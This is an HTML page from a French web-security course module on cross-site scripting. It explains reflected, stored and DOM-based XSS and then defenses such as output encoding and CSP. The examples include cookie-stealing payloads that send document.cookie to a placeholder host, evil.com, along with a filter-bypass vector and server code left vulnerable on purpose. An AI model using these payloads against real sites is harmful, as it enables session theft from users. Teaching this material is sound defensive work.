@@ -1,0 +1,220 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <meta name="referrer" content="no-referrer">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' 'unsafe-inline' https://cdnjs.cloudflare.com https://cdn.tailwindcss.com https://cdn.jsdelivr.net https://unpkg.com; style-src 'self' 'unsafe-inline' https://fonts.googleapis.com https://cdnjs.cloudflare.com https://cdn.jsdelivr.net; img-src 'self' data: blob:; font-src 'self' https://fonts.gstatic.com https://fonts.googleapis.com; connect-src 'self' http://localhost:4000 https://api.alaaelhussein.fr; object-src 'none'; base-uri 'self';">
+  <title>S03 — XSS Cross-Site Scripting | Formation Sécurité Web</title>
+  <link rel="stylesheet" href="../shared.css">
+</head>
+<body>
+<header class="site-header">
+  <span class="header-title">🛡️ Sécurité Web</span>
+  <span class="header-sub">S03 — XSS Cross-Site Scripting</span>
+  <a class="back-link" href="../index.html">← Modules</a>
+</header>
+<div class="layout">
+  <nav class="sidebar">
+    <div class="sidebar-title">S03 — XSS</div>
+    <a href="#s1" class="nav-link">1. Qu'est-ce que XSS ?</a>
+    <a href="#s2" class="nav-link">2. Reflected XSS</a>
+    <a href="#s3" class="nav-link">3. Stored XSS</a>
+    <a href="#s4" class="nav-link">4. DOM-based XSS</a>
+    <a href="#s5" class="nav-link">5. Défenses & CSP</a>
+    <a href="exercices.html" class="nav-link" style="margin-top:1rem;color:var(--sec)">→ Exercices</a>
+    <a href="mini-projet/index.html" class="nav-link" style="color:var(--yellow)">→ Mini-projet</a>
+    <a href="../quiz/quiz.html?module=S03" class="nav-link" style="color:var(--purple)">→ QCM S03</a>
+  </nav>
+  <main class="content">
+
+    <section id="s1" class="section reveal">
+      <div style="font-size:0.72rem;font-weight:700;letter-spacing:2px;text-transform:uppercase;color:var(--sec);margin-bottom:0.5rem">MODULE S03</div>
+      <h1>XSS — Cross-Site Scripting</h1>
+      <p>XSS est une injection de code côté client. L'attaquant injecte du JavaScript malveillant dans une page web qui sera exécuté dans le navigateur des victimes. Classé dans A03 (Injection) de l'OWASP 2021.</p>
+
+      <h2>1. Impact d'une XSS</h2>
+      <div style="display:grid;grid-template-columns:repeat(auto-fit,minmax(190px,1fr));gap:0.7rem;margin-top:0.8rem">
+        <div class="card" style="gap:0.4rem">
+          <div style="font-size:1.2rem">🍪</div>
+          <div style="font-weight:700;font-size:0.85rem;color:var(--sec)">Vol de cookies</div>
+          <div style="font-size:0.75rem;color:var(--muted)"><code>document.cookie</code> → hijack de session</div>
+        </div>
+        <div class="card" style="gap:0.4rem">
+          <div style="font-size:1.2rem">🔑</div>
+          <div style="font-weight:700;font-size:0.85rem;color:var(--yellow)">Keylogging</div>
+          <div style="font-size:0.75rem;color:var(--muted)">Capture de tous les keystrokes (mots de passe)</div>
+        </div>
+        <div class="card" style="gap:0.4rem">
+          <div style="font-size:1.2rem">🎭</div>
+          <div style="font-weight:700;font-size:0.85rem;color:var(--blue)">Défacement</div>
+          <div style="font-size:0.75rem;color:var(--muted)">Modifier le contenu visible de la page</div>
+        </div>
+        <div class="card" style="gap:0.4rem">
+          <div style="font-size:1.2rem">📡</div>
+          <div style="font-weight:700;font-size:0.85rem;color:var(--green)">Phishing</div>
+          <div style="font-size:0.75rem;color:var(--muted)">Faux formulaire de connexion sur le vrai domaine</div>
+        </div>
+      </div>
+
+      <div class="warn" style="margin-top:1rem">
+        <strong>⚠️ Same-Origin Trust :</strong> Un script XSS s'exécute dans le contexte du site vulnérable. Il a accès aux cookies, localStorage, sessionStorage, et peut faire des requêtes authentifiées au nom de la victime (CSRF via XSS).
+      </div>
+    </section>
+
+    <section id="s2" class="section reveal">
+      <h2>2. Reflected XSS</h2>
+      <p>Le payload est inclus dans la requête (URL, formulaire) et immédiatement reflété dans la réponse HTML sans être stocké.</p>
+
+      <h3>Exemple classique — paramètre de recherche</h3>
+      <pre><code><span class="cm">// URL vulnérable</span>
+<span class="sec-payload">https://site.com/search?q=&lt;script&gt;alert('XSS')&lt;/script&gt;</span>
+
+<span class="cm">// Côté serveur (code vulnérable)</span>
+app.get(<span class="str">'/search'</span>, (req, res) => {
+  res.send(<span class="str">`&lt;h2&gt;Résultats pour : </span><span class="sec-danger">${req.query.q}</span><span class="str">&lt;/h2&gt;`</span>);  <span class="cm">// ← Injection directe !</span>
+});
+
+<span class="cm">// La page HTML générée contient</span>
+&lt;h2&gt;Résultats pour : <span class="sec-danger">&lt;script&gt;alert('XSS')&lt;/script&gt;</span>&lt;/h2&gt;</code></pre>
+
+      <h3>Payload de vol de cookie</h3>
+      <pre><code><span class="cm">// Payload envoyé via URL à la victime</span>
+<span class="sec-payload">?q=&lt;script&gt;document.location='https://evil.com/steal?c='+document.cookie&lt;/script&gt;</span>
+
+<span class="cm">// Payload sans balise script (contournement de filtres basiques)</span>
+<span class="sec-payload">?q=&lt;img src=x onerror="fetch('https://evil.com/'+document.cookie)"&gt;</span>
+<span class="sec-payload">?q=&lt;svg onload="eval(atob('base64encodedpayload'))"&gt;</span></code></pre>
+
+      <div class="info">
+        <strong>💡 BeEF :</strong> Browser Exploitation Framework — outil de pentest qui crée un hook XSS persistant pour contrôler le navigateur de la victime à distance. Utilisé en red team avec autorisation.
+      </div>
+    </section>
+
+    <section id="s3" class="section reveal">
+      <h2>3. Stored XSS (Persistent)</h2>
+      <p>Le payload est stocké en base de données et servi à tous les visiteurs. C'est la forme la plus dangereuse car elle est passive — la victime n'a pas besoin de cliquer sur un lien.</p>
+
+      <h3>Forum / commentaires vulnérables</h3>
+      <pre><code><span class="cm">// Attaquant poste un commentaire contenant</span>
+<span class="sec-danger">&lt;script&gt;
+  var img = new Image();
+  img.src = 'https://evil.com/log?cookie=' + btoa(document.cookie);
+&lt;/script&gt;</span>
+
+<span class="cm">// Code serveur vulnérable — stocke sans sanitiser</span>
+app.post(<span class="str">'/comment'</span>, (req, res) => {
+  db.query(<span class="str">'INSERT INTO comments (body) VALUES (?)'</span>, [req.body.text]);  <span class="cm">// ← Texte brut !</span>
+});
+
+<span class="cm">// Et affiche sans échapper</span>
+<span class="sec-danger">res.send(`&lt;div&gt;${comment.body}&lt;/div&gt;`);</span>   <span class="cm">// ← Exécuté chez chaque visiteur !</span></code></pre>
+
+      <h3>Vecteurs courants</h3>
+      <ul>
+        <li>Champs de commentaires, forums, messageries</li>
+        <li>Profil utilisateur (bio, nom, avatar URL)</li>
+        <li>Logs affichés dans des dashboards admin</li>
+        <li>Attributs HTML (href, src, style, event handlers)</li>
+        <li>Import CSV/JSON affiché dans l'interface</li>
+      </ul>
+    </section>
+
+    <section id="s4" class="section reveal">
+      <h2>4. DOM-based XSS</h2>
+      <p>Le payload est injecté directement dans le DOM via JavaScript côté client, sans passer par le serveur. Le serveur envoie une page "propre" mais le JS client crée la vulnérabilité.</p>
+
+      <h3>Sources et puits (sinks)</h3>
+      <pre><code><span class="cm">// Sources dangereuses (attacker-controlled)</span>
+<span class="sec-danger">location.hash</span>       <span class="cm">→ URL fragment #payload</span>
+<span class="sec-danger">location.search</span>     <span class="cm">→ ?q=payload</span>
+<span class="sec-danger">document.referrer</span>
+<span class="sec-danger">postMessage</span>
+
+<span class="cm">// Sinks dangereux (exécutent du HTML/JS)</span>
+<span class="sec-danger">element.innerHTML = source;   </span>    <span class="cm">← Exécute le HTML</span>
+<span class="sec-danger">eval(source);</span>
+<span class="sec-danger">document.write(source);</span>
+<span class="sec-danger">setTimeout(source);</span>             <span class="cm">← Si source est une string</span>
+<span class="sec-danger">location.href = 'javascript:' + source;</span></code></pre>
+
+      <h3>Exemple concret</h3>
+      <pre><code><span class="cm">// Code vulnérable côté client</span>
+<span class="kw">const</span> name = <span class="kw">new</span> URLSearchParams(location.search).get(<span class="str">'name'</span>);
+document.getElementById(<span class="str">'greeting'</span>)<span class="sec-danger">.innerHTML</span> = <span class="str">'Bonjour '</span> + name;
+
+<span class="cm">// URL d'attaque</span>
+<span class="sec-payload">?name=&lt;img src=x onerror=alert(document.cookie)&gt;</span>
+
+<span class="cm">// Correction</span>
+document.getElementById(<span class="str">'greeting'</span>)<span class="sec-safe">.textContent</span> = <span class="str">'Bonjour '</span> + name; <span class="cm">// ✅</span></code></pre>
+
+      <div class="danger">
+        <strong>⚠️ DOM XSS et les frameworks :</strong> React, Vue, Angular ont des protections intégrées (auto-escape) SAUF quand vous utilisez <code>dangerouslySetInnerHTML</code> (React), <code>v-html</code> (Vue), ou <code>[innerHTML]</code> (Angular). Évitez ces directives avec des données non fiables.
+      </div>
+    </section>
+
+    <section id="s5" class="section reveal">
+      <h2>5. Défenses & Content Security Policy</h2>
+
+      <h3>Output encoding — la règle absolue</h3>
+      <pre><code><span class="cm">// Toujours encoder AVANT d'insérer dans le HTML</span>
+<span class="kw">function</span> htmlEscape(str) {
+  <span class="kw">return</span> str
+    .replace(<span class="str">/&amp;/g</span>, <span class="str">'&amp;amp;'</span>)
+    .replace(<span class="str">/&lt;/g</span>, <span class="str">'&amp;lt;'</span>)
+    .replace(<span class="str">/&gt;/g</span>, <span class="str">'&amp;gt;'</span>)
+    .replace(<span class="str">/"/g</span>, <span class="str">'&amp;quot;'</span>)
+    .replace(<span class="str">/'/g</span>, <span class="str">'&amp;#39;'</span>);
+}
+
+<span class="cm">// Serveur — bibliothèques recommandées</span>
+<span class="sec-safe">he.encode(userInput);              // npm: he</span>
+<span class="sec-safe">DOMPurify.sanitize(html);          // npm: dompurify (HTML riche)</span>
+<span class="sec-safe">escapeHtml(userInput);             // npm: escape-html</span>
+
+<span class="cm">// Côté client — préférer textContent</span>
+<span class="sec-safe">element.textContent = userInput;   // Jamais d'exécution HTML</span></code></pre>
+
+      <h3>Content Security Policy (CSP)</h3>
+      <pre><code><span class="cm">// En-tête HTTP de protection</span>
+Content-Security-Policy: <span class="sec-safe">
+  default-src 'self';
+  script-src 'self' 'nonce-RANDOM123';
+  style-src 'self' 'unsafe-inline';
+  img-src 'self' data: https:;
+  object-src 'none';
+  base-uri 'self';</span>
+
+<span class="cm">// Avec nonce — seuls les scripts avec le bon nonce s'exécutent</span>
+&lt;script nonce="RANDOM123"&gt;...trusted code...&lt;/script&gt;
+
+<span class="cm">// En-têtes additionnels</span>
+X-Content-Type-Options: nosniff
+X-Frame-Options: DENY
+Referrer-Policy: strict-origin-when-cross-origin</code></pre>
+
+      <h3>Checklist anti-XSS</h3>
+      <ul>
+        <li>Encoder toutes les sorties HTML (jamais <code>innerHTML</code> avec données utilisateur)</li>
+        <li>Valider les inputs côté serveur (whitelist de caractères autorisés)</li>
+        <li>Cookie <code>HttpOnly</code> : inaccessible via <code>document.cookie</code></li>
+        <li>Cookie <code>SameSite=Strict</code> : protection CSRF</li>
+        <li>CSP stricte avec nonce ou hash</li>
+        <li>DOMPurify pour le contenu HTML riche (éditeurs WYSIWYG)</li>
+        <li>Audit <code>v-html</code> / <code>dangerouslySetInnerHTML</code> dans les frameworks</li>
+      </ul>
+
+      <div style="display:flex;gap:0.7rem;flex-wrap:wrap;margin-top:1.5rem">
+        <a href="exercices.html" class="btn btn-sec">→ Exercices</a>
+        <a href="mini-projet/index.html" class="btn btn-primary">👾 XSS Playground</a>
+        <a href="../quiz/quiz.html?module=S03" class="btn btn-blue">📝 QCM S03</a>
+      </div>
+    </section>
+
+  </main>
+</div>
+<footer class="site-footer">Formation Sécurité Web · S03 — XSS Cross-Site Scripting</footer>
+<script src="../shared.js" defer></script>
+</body>
+</html>
